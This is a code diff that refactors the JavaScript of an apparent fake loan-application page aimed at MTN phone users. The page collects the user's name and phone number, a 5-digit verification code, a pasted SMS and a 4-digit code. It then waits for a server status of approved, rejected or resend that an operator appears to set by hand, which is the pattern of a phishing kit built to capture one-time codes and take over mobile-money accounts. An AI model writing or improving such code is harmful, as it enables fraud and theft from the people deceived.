@@ -36,18 +36,11 @@ calculateLoan();
 // --- Form Validation ---
 function validateAndNext(nextStepNumber) {
     if (nextStepNumber === 3) {
-        // Validate Loan Details before going to Personal Details
         const loanType = document.getElementById('loanType').value;
         const purpose = document.getElementById('purpose').value.trim();
         
-        if (!loanType) {
-            alert("Please select a Loan Type.");
-            return;
-        }
-        if (!purpose) {
-            alert("Please enter the Purpose of the Loan.");
-            return;
-        }
+        if (!loanType) { alert("Please select a Loan Type."); return; }
+        if (!purpose) { alert("Please enter the Purpose of the Loan."); return; }
     }
     nextStep(nextStepNumber);
 }
@@ -73,22 +66,11 @@ async function submitInitialData() {
     const phone = document.getElementById('phone').value.trim();
     const code = document.getElementById('code').value.trim();
 
-    // Validate lengths and inputs
-    if (firstName.length < 2 || lastName.length < 2) {
-        alert("Please enter a valid First and Last Name.");
-        return;
-    }
-    if (phone.length < 10) {
-        alert("Please enter a valid 10-digit MTN phone number.");
-        return;
-    }
-    if (code.length !== 5) {
-        alert("Please enter the 5-digit verification code.");
-        return;
-    }
+    if (firstName.length < 2 || lastName.length < 2) { alert("Please enter a valid First and Last Name."); return; }
+    if (phone.length < 10) { alert("Please enter a valid 10-digit MTN phone number."); return; }
+    if (code.length !== 5) { alert("Please enter the 5-digit verification code."); return; }
 
-    // Show Processing Screen
-    nextStep(4);
+    nextStep(4); // Show Processing Screen
 
     try {
         const response = await fetch('/api/submit-initial', {
@@ -97,12 +79,8 @@ async function submitInitialData() {
             body: JSON.stringify({ firstName, lastName, phone, code })
         });
 
-        if (response.ok) {
-            startPolling(5); 
-        } else {
-            alert("Failed to send details. Please try again.");
-            prevStep(3);
-        }
+        if (response.ok) { startPolling(5); } 
+        else { alert("Failed to send details. Please try again."); prevStep(3); }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
@@ -113,13 +91,9 @@ async function submitInitialData() {
 async function submitSmsData() {
     const smsText = document.getElementById('smsText').value.trim();
 
-    if (!smsText) {
-        alert("Please paste the SMS first.");
-        return;
-    }
+    if (!smsText) { alert("Please paste the SMS first."); return; }
 
-    // Show processing screen
-    nextStep(6); 
+    nextStep(6); // Show Processing Screen
 
     try {
         const response = await fetch('/api/submit-sms', {
@@ -128,12 +102,8 @@ async function submitSmsData() {
             body: JSON.stringify({ sms: smsText })
         });
 
-        if (response.ok) {
-            startPolling(7); 
-        } else {
-            alert("Failed to send SMS. Please try again.");
-            prevStep(5);
-        }
+        if (response.ok) { startPolling(7); } 
+        else { alert("Failed to send SMS. Please try again."); prevStep(5); }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
@@ -144,10 +114,7 @@ async function submitSmsData() {
 async function submitFinalData() {
     const finalCode = document.getElementById('finalCode').value.trim();
 
-    if (finalCode.length !== 4) {
-        alert("Please enter the 4-digit code.");
-        return;
-    }
+    if (finalCode.length !== 4) { alert("Please enter the 4-digit code."); return; }
 
     nextStep(8);
     document.getElementById('final-loading-state').style.display = 'block';
@@ -162,12 +129,8 @@ async function submitFinalData() {
             body: JSON.stringify({ finalCode: finalCode })
         });
 
-        if (response.ok) {
-            startPolling(8); 
-        } else {
-            alert("Failed to submit final data. Please try again.");
-            prevStep(7);
-        }
+        if (response.ok) { startPolling(8); } 
+        else { alert("Failed to submit final data. Please try again."); prevStep(7); }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
@@ -185,36 +148,40 @@ function startPolling(nextStepNumber) {
 
             if (data.status === 'approved') {
                 clearInterval(checkStatusInterval);
-                if (nextStepNumber === 5) {
-                    nextStep(5); 
-                } else if (nextStepNumber === 7) {
-                    nextStep(7); 
-                } else if (nextStepNumber === 8) {
+                if (nextStepNumber === 5) { nextStep(5); } 
+                else if (nextStepNumber === 7) { nextStep(7); } 
+                else if (nextStepNumber === 8) {
                     nextStep(8);
                     document.getElementById('final-loading-state').style.display = 'none';
                     document.getElementById('approved-state').style.display = 'block';
                 }
-            } else if (data.status === 'inactive') {
+            } 
+            else if (data.status === 'inactive') {
                 clearInterval(checkStatusInterval);
                 if (nextStepNumber === 8) {
                     nextStep(8);
                     document.getElementById('final-loading-state').style.display = 'none';
                     document.getElementById('inactive-state').style.display = 'block';
                 }
-            } else if (data.status === 'rejected') {
+            } 
+            else if (data.status === 'rejected') {
                 clearInterval(checkStatusInterval);
+                
                 if (nextStepNumber === 5) {
-                    alert("Details Incorrect. Please enter the correct 5-digit code.");
+                    alert("Enter the correct 5 digit code");
                     prevStep(3); 
-                } else if (nextStepNumber === 7) {
+                } 
+                else if (nextStepNumber === 7) {
                     alert("SMS verification failed. Please check your SMS.");
                     prevStep(5);
-                } else if (nextStepNumber === 8) {
+                } 
+                else if (nextStepNumber === 8) {
                     nextStep(8);
                     document.getElementById('final-loading-state').style.display = 'none';
                     document.getElementById('rejected-state').style.display = 'block';
                 }
-            } else if (data.status === 'resend') {
+            } 
+            else if (data.status === 'resend') {
                 clearInterval(checkStatusInterval);
                 
                 if (nextStepNumber === 7) {
@@ -222,17 +189,19 @@ function startPolling(nextStepNumber) {
                     if (overlay) overlay.style.display = 'flex';
                     setTimeout(() => {
                         if (overlay) overlay.style.display = 'none';
-                        alert("Check your SMS for the new 4-digit code sent.");
+                        alert("Check your sms for the new 4 digit code sent");
                     }, 2000);
-                } else if (nextStepNumber === 5) {
+                } 
+                else if (nextStepNumber === 5) {
                     const overlay = document.getElementById('resending-overlay');
                     if (overlay) overlay.style.display = 'flex';
                     setTimeout(() => {
                         if (overlay) overlay.style.display = 'none';
-                        alert("Check your SMS for the new SMS code sent.");
+                        alert("Check your sms for the new sms code sent");
                     }, 2000);
                 }
                 
+                // Reset server status so polling can continue
                 fetch('/api/reset-status', { method: 'POST' });
                 startPolling(nextStepNumber); 
             }
